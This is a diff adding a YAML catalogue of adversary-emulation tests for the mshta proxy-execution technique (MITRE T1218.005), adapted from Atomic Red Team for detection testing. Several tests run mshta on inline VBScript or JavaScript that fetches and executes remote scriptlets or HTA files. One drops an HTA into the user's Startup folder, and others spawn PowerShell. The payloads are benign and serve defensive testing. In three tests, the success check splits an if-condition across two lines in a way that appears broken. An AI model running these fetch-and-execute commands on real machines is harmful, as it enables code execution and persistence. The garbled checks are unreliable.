@@ -1,0 +1,600 @@
+attack_technique: T1218.005
+display_name: 'System Binary Proxy Execution: Mshta'
+tactics:
+  - stealth
+description: |
+  Adversaries use the signed Windows binary mshta.exe to run HTML Applications and inline script (JavaScript, VBScript) from files, URLs, Startup folders or javascript:, vbscript: and about: arguments, so their code runs under a trusted Microsoft program. The same HTA engine can be reached through rundll32 and mshtml.dll.
+defenses:
+  - Blocking mshta.exe with application control where HTAs are not used, and the ASR rule for obfuscated scripts.
+  - Alerting on mshta with inline script, URLs or children such as powershell and cmd.
+tests:
+  - id: 06f859c4-286c-4fe8-ac0f-82c1dd26c8ec
+    name: mshta runs JavaScript that loads a remote scriptlet with GetObject
+    description: 'Runs mshta.exe with an inline javascript: URL that loads a remote .sct scriptlet through GetObject(''script:…'')
+      and calls it; the scriptlet starts Calculator.'
+    source:
+      type: art
+      art_guid: 1483fab9-4f52-4217-a9ce-daa9d7747cae
+      art_name: Mshta executes JavaScript Scheme Fetch Remote Payload With GetObject
+      changes: The scriptlet URL is pinned to ART commit a0e3f9b (ART uses master); Calculator and mshta processes
+        running before are recorded and only new ones are stopped; success checks a new Calculator appeared.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      file_url:
+        description: Scriptlet to load.
+        type: string
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.005/src/mshta.sct
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','mshta' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1218.005-before.txt"
+        mshta.exe "javascript:a=(GetObject('script:#{file_url}')).Exec();close();"
+        Start-Sleep -Seconds 8
+        if ($before = @(Get-Content "$env:TEMP\simtest-T1218.005-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }).Count -eq 0) { exit 1 }
+        exit 0
+    success_criteria: The scriptlet runs and Calculator opens.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.005-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','mshta' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1218.005-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.005-before.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','mshta' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1218.005-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: 'mshta.exe with javascript:, vbscript: or about: arguments, with http(s) URLs or HTA files from user
+        folders, and child processes of mshta (cmd, powershell, calc in tests); HTA files in Startup folders; script:
+        GetObject monikers (Sysmon 1 and 3).'
+      false_positives: A few legacy line-of-business apps use HTA; mshta with inline script or remote URLs is almost
+        never legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1218/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.005/T1218.005.yaml
+
+  - id: b5ec3c91-1700-443a-bac8-7562992b495c
+    name: mshta runs VBScript that starts PowerShell on a script
+    description: 'Runs mshta.exe with an inline vbscript: URL that starts PowerShell on a script file (ART''s script
+      lists local users and groups); the PowerShell window stays open, as in ART.'
+    source:
+      type: art
+      art_guid: 906865c3-e05f-4acc-85c4-fbc185455095
+      art_name: Mshta executes VBScript to execute malicious command
+      changes: The script comes from the hash-pinned manifest; the PowerShell window it opens is found by its command
+        line and closed in cleanup, which is verified; success checks PowerShell was started on the script.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1218-005-ps1
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'mshta' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1218.005-ps-before.txt"
+        Start-Process mshta.exe -ArgumentList 'vbscript:Execute("CreateObject(""Wscript.Shell"").Run ""powershell -noexit -file #{tool:art-t1218-005-ps1}"":close")'
+        Start-Sleep -Seconds 4
+        $seen = Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | Where-Object { $_.CommandLine -match "powershell\.ps1" }
+        if (-not $seen) { exit 1 }
+        exit 0
+    success_criteria: mshta starts PowerShell on the script.
+    cleanup:
+      shell: powershell
+      command: |
+        Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | Where-Object { $_.CommandLine -match "powershell\.ps1" -and $_.ProcessId -ne $PID } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+        Get-Process -Name mshta -ErrorAction SilentlyContinue | Where-Object { $before = @(Get-Content "$env:TEMP\simtest-T1218.005-ps-before.txt" -ErrorAction SilentlyContinue); $before -notcontains [string]$_.Id } | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | Where-Object { $_.CommandLine -match "powershell\.ps1" -and $_.ProcessId -ne $PID }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1218.005-ps-before.txt" -Force -ErrorAction SilentlyContinue
+        exit 0
+    analyst_notes:
+      triage: 'mshta.exe with javascript:, vbscript: or about: arguments, with http(s) URLs or HTA files from user
+        folders, and child processes of mshta (cmd, powershell, calc in tests); HTA files in Startup folders; script:
+        GetObject monikers (Sysmon 1 and 3).'
+      false_positives: A few legacy line-of-business apps use HTA; mshta with inline script or remote URLs is almost
+        never legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1218/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.005/T1218.005.yaml
+
+  - id: 1bc98f7c-0946-4a0e-b2f7-e5fffbe68c20
+    name: HTA downloaded into the Startup folder and run with mshta
+    description: Downloads an HTA into the user's Startup folder, so it would also run at every logon, and runs it
+      with mshta; the HTA starts Calculator.
+    source:
+      type: art
+      art_guid: c4b97eeb-5249-4455-a607-59f95485cb45
+      art_name: Mshta Executes Remote HTML Application (HTA)
+      changes: The HTA URL is pinned to ART commit a0e3f9b; the file is named simtest-… and the test is skipped if
+        it already exists; only Calculator processes the test started are stopped (ART stops every Calculator); success
+        checks a new Calculator appeared; cleanup removes the HTA from Startup and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      hta_url:
+        description: HTA to download.
+        type: string
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.005/src/T1218.005.hta
+    dependencies:
+      - check: if (Test-Path "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest-T1218.005.hta") {
+          exit 1 } else { exit 0 }
+        shell: powershell
+        description: The HTA is not already in the Startup folder
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','mshta' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1218.005-before.txt"
+        $var = Invoke-WebRequest "#{hta_url}" -UseBasicParsing
+        $var.Content | Out-File "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest-T1218.005.hta"
+        mshta "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest-T1218.005.hta"
+        Start-Sleep -Seconds 10
+        if ($before = @(Get-Content "$env:TEMP\simtest-T1218.005-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id }).Count -eq 0) { exit 1 }
+        exit 0
+    success_criteria: The HTA in the Startup folder runs and Calculator opens.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.005-before.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','mshta' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest-T1218.005.hta" -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest-T1218.005.hta") { exit 1 }
+        if (-not (Test-Path "$env:TEMP\simtest-T1218.005-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1218.005-before.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc','mshta' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1218.005-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: 'mshta.exe with javascript:, vbscript: or about: arguments, with http(s) URLs or HTA files from user
+        folders, and child processes of mshta (cmd, powershell, calc in tests); HTA files in Startup folders; script:
+        GetObject monikers (Sysmon 1 and 3). New .hta files in Startup folders.'
+      false_positives: A few legacy line-of-business apps use HTA; mshta with inline script or remote URLs is almost
+        never legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1218/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.005/T1218.005.yaml
+
+  - id: 433657ff-85e7-417b-8207-0a76652fb003
+    name: HTA with JScript run from a local UNC path as if by a remote host (AtomicTestHarnesses)
+    description: Runs an HTA through a local UNC path, simulating mshta being started by a remote host for lateral
+      movement.
+    source:
+      type: art
+      art_guid: 007e5672-2088-4853-a562-7490ddc19447
+      art_name: Invoke HTML Application - Jscript Engine over Local UNC Simulating Lateral Movement
+      changes: Errors are caught and turned into a failed result; the harness cleans up after itself; success checks
+        the harness's TestSuccess result.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: |
+          $m = Get-Module -Name AtomicTestHarnesses -ListAvailable
+          if (-not $m -or -not $m.ExportedCommands['Invoke-ATHHTMLApplication']) { exit 1 } else { exit 0 }
+        install: Install-Module -Name AtomicTestHarnesses -Scope CurrentUser -Force
+        shell: powershell
+        description: The AtomicTestHarnesses module is installed (install step uses the PowerShell Gallery)
+    execute:
+      shell: powershell
+      command: |
+        try { $result = Invoke-ATHHTMLApplication -HTAFilePath #{hta_file_path} -ScriptEngine #{script_engine} -AsLocalUNCPath -SimulateLateralMovement -MSHTAFilePath #{mshta_file_path} -ErrorAction Stop }
+        catch { Write-Error $_; exit 1 }
+        $result | Format-List | Out-String | Write-Output
+        if (-not $result.TestSuccess) { Write-Error "the HTA did not run its test code"; exit 1 }
+        exit 0
+    success_criteria: The harness runs the HTML application and reports TestSuccess.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'mshta.exe with javascript:, vbscript: or about: arguments, with http(s) URLs or HTA files from user
+        folders, and child processes of mshta (cmd, powershell, calc in tests); HTA files in Startup folders; script:
+        GetObject monikers (Sysmon 1 and 3).'
+      false_positives: A few legacy line-of-business apps use HTA; mshta with inline script or remote URLs is almost
+        never legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1218/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.005/T1218.005.yaml
+      - https://github.com/redcanaryco/AtomicTestHarnesses
+    input_arguments:
+      script_engine:
+        description: Script Engine to use
+        type: string
+        default: JScript
+      hta_file_path:
+        description: HTA file name and or path to be used
+        type: string
+        default: Test.hta
+      mshta_file_path:
+        description: Location of mshta.exe
+        type: string
+        default: $env:windir\system32\mshta.exe
+
+  - id: cb644d70-4cda-4a15-be6e-3321028cdebb
+    name: HTA with JScript opened as if double-clicked (AtomicTestHarnesses)
+    description: Runs an HTA the way a user's double-click does.
+    source:
+      type: art
+      art_guid: 58a193ec-131b-404e-b1ca-b35cf0b18c33
+      art_name: Invoke HTML Application - Jscript Engine Simulating Double Click
+      changes: Errors are caught and turned into a failed result; the harness cleans up after itself; success checks
+        the harness's TestSuccess result.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: |
+          $m = Get-Module -Name AtomicTestHarnesses -ListAvailable
+          if (-not $m -or -not $m.ExportedCommands['Invoke-ATHHTMLApplication']) { exit 1 } else { exit 0 }
+        install: Install-Module -Name AtomicTestHarnesses -Scope CurrentUser -Force
+        shell: powershell
+        description: The AtomicTestHarnesses module is installed (install step uses the PowerShell Gallery)
+    execute:
+      shell: powershell
+      command: |
+        try { $result = Invoke-ATHHTMLApplication -HTAFilePath #{hta_file_path} -ScriptEngine #{script_engine} -SimulateUserDoubleClick -ErrorAction Stop }
+        catch { Write-Error $_; exit 1 }
+        $result | Format-List | Out-String | Write-Output
+        if (-not $result.TestSuccess) { Write-Error "the HTA did not run its test code"; exit 1 }
+        exit 0
+    success_criteria: The harness runs the HTML application and reports TestSuccess.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'mshta.exe with javascript:, vbscript: or about: arguments, with http(s) URLs or HTA files from user
+        folders, and child processes of mshta (cmd, powershell, calc in tests); HTA files in Startup folders; script:
+        GetObject monikers (Sysmon 1 and 3).'
+      false_positives: A few legacy line-of-business apps use HTA; mshta with inline script or remote URLs is almost
+        never legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1218/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.005/T1218.005.yaml
+      - https://github.com/redcanaryco/AtomicTestHarnesses
+    input_arguments:
+      script_engine:
+        description: Script Engine to use
+        type: string
+        default: JScript
+      hta_file_path:
+        description: HTA file name and or path to be used
+        type: string
+        default: Test.hta
+
+  - id: bf20df3c-fafc-4891-986a-657040461666
+    name: HTA run straight from a URL with mshta (AtomicTestHarnesses)
+    description: Has mshta.exe load and run an HTA directly from a URL.
+    source:
+      type: art
+      art_guid: 39ceed55-f653-48ac-bd19-aceceaf525db
+      art_name: Invoke HTML Application - Direct download from URI
+      changes: Errors are caught and turned into a failed result; the harness cleans up after itself; success checks
+        the harness's TestSuccess result.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    dependencies:
+      - check: |
+          $m = Get-Module -Name AtomicTestHarnesses -ListAvailable
+          if (-not $m -or -not $m.ExportedCommands['Invoke-ATHHTMLApplication']) { exit 1 } else { exit 0 }
+        install: Install-Module -Name AtomicTestHarnesses -Scope CurrentUser -Force
+        shell: powershell
+        description: The AtomicTestHarnesses module is installed (install step uses the PowerShell Gallery)
+    execute:
+      shell: powershell
+      command: |
+        try { $result = Invoke-ATHHTMLApplication -HTAUri #{hta_uri} -MSHTAFilePath #{mshta_file_path} -ErrorAction Stop }
+        catch { Write-Error $_; exit 1 }
+        $result | Format-List | Out-String | Write-Output
+        if (-not $result.TestSuccess) { Write-Error "the HTA did not run its test code"; exit 1 }
+        exit 0
+    success_criteria: The harness runs the HTML application and reports TestSuccess.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'mshta.exe with javascript:, vbscript: or about: arguments, with http(s) URLs or HTA files from user
+        folders, and child processes of mshta (cmd, powershell, calc in tests); HTA files in Startup folders; script:
+        GetObject monikers (Sysmon 1 and 3).'
+      false_positives: A few legacy line-of-business apps use HTA; mshta with inline script or remote URLs is almost
+        never legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1218/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.005/T1218.005.yaml
+      - https://github.com/redcanaryco/AtomicTestHarnesses
+    input_arguments:
+      mshta_file_path:
+        description: Location of mshta.exe
+        type: string
+        default: $env:windir\system32\mshta.exe
+      hta_uri:
+        description: URI to HTA
+        type: string
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/24549e3866407c3080b95b6afebf78e8acd23352/atomics/T1218.005/src/T1218.005.hta
+
+  - id: fd7fc8d8-0847-4709-b0da-0f408a150f92
+    name: Inline HTA script run through rundll32 and mshtml (AtomicTestHarnesses)
+    description: 'Runs inline HTA script through rundll32.exe and mshtml.dll''s RunHTMLApplication export with an
+      about: protocol handler, so mshta.exe never appears.'
+    source:
+      type: art
+      art_guid: e7e3a525-7612-4d68-a5d3-c4649181b8af
+      art_name: Invoke HTML Application - JScript Engine with Rundll32 and Inline Protocol Handler
+      changes: Errors are caught and turned into a failed result; the harness cleans up after itself; success checks
+        the harness's TestSuccess result.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: |
+          $m = Get-Module -Name AtomicTestHarnesses -ListAvailable
+          if (-not $m -or -not $m.ExportedCommands['Invoke-ATHHTMLApplication']) { exit 1 } else { exit 0 }
+        install: Install-Module -Name AtomicTestHarnesses -Scope CurrentUser -Force
+        shell: powershell
+        description: The AtomicTestHarnesses module is installed (install step uses the PowerShell Gallery)
+    execute:
+      shell: powershell
+      command: |
+        try { $result = Invoke-ATHHTMLApplication -ScriptEngine #{script_engine} -InlineProtocolHandler #{protocol_handler} -UseRundll32 -Rundll32FilePath #{rundll32_file_path} -ErrorAction Stop }
+        catch { Write-Error $_; exit 1 }
+        $result | Format-List | Out-String | Write-Output
+        if (-not $result.TestSuccess) { Write-Error "the HTA did not run its test code"; exit 1 }
+        exit 0
+    success_criteria: The harness runs the HTML application and reports TestSuccess.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'mshta.exe with javascript:, vbscript: or about: arguments, with http(s) URLs or HTA files from user
+        folders, and child processes of mshta (cmd, powershell, calc in tests); HTA files in Startup folders; script:
+        GetObject monikers (Sysmon 1 and 3).'
+      false_positives: A few legacy line-of-business apps use HTA; mshta with inline script or remote URLs is almost
+        never legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1218/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.005/T1218.005.yaml
+      - https://github.com/redcanaryco/AtomicTestHarnesses
+    input_arguments:
+      rundll32_file_path:
+        description: Location of rundll32.exe
+        type: string
+        default: $env:windir\system32\rundll32.exe
+      script_engine:
+        description: Script Engine to use
+        type: string
+        default: JScript
+      protocol_handler:
+        description: Protocol Handler to use
+        type: string
+        default: About
+
+  - id: 6866c84a-9e28-471c-8de6-0f22f7710153
+    name: 'Inline HTA script run with mshta and an about: protocol handler (AtomicTestHarnesses)'
+    description: 'Runs inline HTA script through mshta.exe with an about: protocol handler.'
+    source:
+      type: art
+      art_guid: d3eaaf6a-cdb1-44a9-9ede-b6c337d0d840
+      art_name: Invoke HTML Application - JScript Engine with Inline Protocol Handler
+      changes: Errors are caught and turned into a failed result; the harness cleans up after itself; success checks
+        the harness's TestSuccess result.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: |
+          $m = Get-Module -Name AtomicTestHarnesses -ListAvailable
+          if (-not $m -or -not $m.ExportedCommands['Invoke-ATHHTMLApplication']) { exit 1 } else { exit 0 }
+        install: Install-Module -Name AtomicTestHarnesses -Scope CurrentUser -Force
+        shell: powershell
+        description: The AtomicTestHarnesses module is installed (install step uses the PowerShell Gallery)
+    execute:
+      shell: powershell
+      command: |
+        try { $result = Invoke-ATHHTMLApplication -ScriptEngine #{script_engine} -InlineProtocolHandler #{protocol_handler} -MSHTAFilePath #{mshta_file_path} -ErrorAction Stop }
+        catch { Write-Error $_; exit 1 }
+        $result | Format-List | Out-String | Write-Output
+        if (-not $result.TestSuccess) { Write-Error "the HTA did not run its test code"; exit 1 }
+        exit 0
+    success_criteria: The harness runs the HTML application and reports TestSuccess.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'mshta.exe with javascript:, vbscript: or about: arguments, with http(s) URLs or HTA files from user
+        folders, and child processes of mshta (cmd, powershell, calc in tests); HTA files in Startup folders; script:
+        GetObject monikers (Sysmon 1 and 3).'
+      false_positives: A few legacy line-of-business apps use HTA; mshta with inline script or remote URLs is almost
+        never legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1218/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.005/T1218.005.yaml
+      - https://github.com/redcanaryco/AtomicTestHarnesses
+    input_arguments:
+      mshta_file_path:
+        description: Location of mshta.exe
+        type: string
+        default: $env:windir\system32\mshta.exe
+      script_engine:
+        description: Script Engine to use
+        type: string
+        default: JScript
+      protocol_handler:
+        description: Protocol Handler to use
+        type: string
+        default: About
+
+  - id: ecbc13fe-a3dd-44e8-8d3e-f1bcdc658bf4
+    name: HTA template PE run over a local UNC path (AtomicTestHarnesses)
+    description: Runs the harness's template HTA as a portable executable-style file over a local UNC path, simulating
+      lateral movement.
+    source:
+      type: art
+      art_guid: b8a8bdb2-7eae-490d-8251-d5e0295b2362
+      art_name: Invoke HTML Application - Simulate Lateral Movement over UNC Path
+      changes: Errors are caught and turned into a failed result; the harness cleans up after itself; success checks
+        the harness's TestSuccess result.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: |
+          $m = Get-Module -Name AtomicTestHarnesses -ListAvailable
+          if (-not $m -or -not $m.ExportedCommands['Invoke-ATHHTMLApplication']) { exit 1 } else { exit 0 }
+        install: Install-Module -Name AtomicTestHarnesses -Scope CurrentUser -Force
+        shell: powershell
+        description: The AtomicTestHarnesses module is installed (install step uses the PowerShell Gallery)
+    execute:
+      shell: powershell
+      command: |
+        try { $result = Invoke-ATHHTMLApplication -TemplatePE -AsLocalUNCPath -MSHTAFilePath #{mshta_file_path} -ErrorAction Stop }
+        catch { Write-Error $_; exit 1 }
+        $result | Format-List | Out-String | Write-Output
+        if (-not $result.TestSuccess) { Write-Error "the HTA did not run its test code"; exit 1 }
+        exit 0
+    success_criteria: The harness runs the HTML application and reports TestSuccess.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: 'mshta.exe with javascript:, vbscript: or about: arguments, with http(s) URLs or HTA files from user
+        folders, and child processes of mshta (cmd, powershell, calc in tests); HTA files in Startup folders; script:
+        GetObject monikers (Sysmon 1 and 3).'
+      false_positives: A few legacy line-of-business apps use HTA; mshta with inline script or remote URLs is almost
+        never legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1218/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.005/T1218.005.yaml
+      - https://github.com/redcanaryco/AtomicTestHarnesses
+    input_arguments:
+      mshta_file_path:
+        description: Location of mshta.exe
+        type: string
+        default: $env:windir\system32\mshta.exe
+
+  - id: d429d4dc-6d22-4551-ad69-330c83641943
+    name: 'mshta about: page runs VBScript that starts PowerShell'
+    description: 'Runs mshta.exe with an about: page whose VBScript starts PowerShell to print a message and sleep,
+      a common first stage of HTA lures.'
+    source:
+      type: art
+      art_guid: 8707a805-2b76-4f32-b1c0-14e558205772
+      art_name: Mshta used to Execute PowerShell
+      changes: Success checks PowerShell was started by the HTA while it ran.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      message:
+        description: Message PowerShell prints.
+        type: string
+        default: Hello,%20MSHTA!
+      seconds_to_sleep:
+        description: Seconds PowerShell waits.
+        type: integer
+        default: 5
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'mshta' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1218.005-ps-before.txt"
+        Start-Process mshta.exe -ArgumentList 'about:<hta:application><script language="VBScript">Close(Execute("CreateObject(""Wscript.Shell"").Run%20""powershell.exe%20-nop%20-Command%20Write-Host%20#{message};Start-Sleep%20-Seconds%20#{seconds_to_sleep}"""))</script>'
+        Start-Sleep -Seconds 3
+        $seen = Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | Where-Object { $_.CommandLine -match "MSHTA" }
+        if (-not $seen) { exit 1 }
+        exit 0
+    success_criteria: mshta starts PowerShell with the message.
+    cleanup:
+      shell: powershell
+      command: |
+        Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | Where-Object { $_.CommandLine -match "MSHTA" -and $_.ProcessId -ne $PID } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+        Get-Process -Name mshta -ErrorAction SilentlyContinue | Where-Object { $before = @(Get-Content "$env:TEMP\simtest-T1218.005-ps-before.txt" -ErrorAction SilentlyContinue); $before -notcontains [string]$_.Id } | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | Where-Object { $_.CommandLine -match "MSHTA" -and $_.ProcessId -ne $PID }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1218.005-ps-before.txt" -Force -ErrorAction SilentlyContinue
+        exit 0
+    analyst_notes:
+      triage: 'mshta.exe with javascript:, vbscript: or about: arguments, with http(s) URLs or HTA files from user
+        folders, and child processes of mshta (cmd, powershell, calc in tests); HTA files in Startup folders; script:
+        GetObject monikers (Sysmon 1 and 3).'
+      false_positives: A few legacy line-of-business apps use HTA; mshta with inline script or remote URLs is almost
+        never legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1218/005/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218.005/T1218.005.yaml
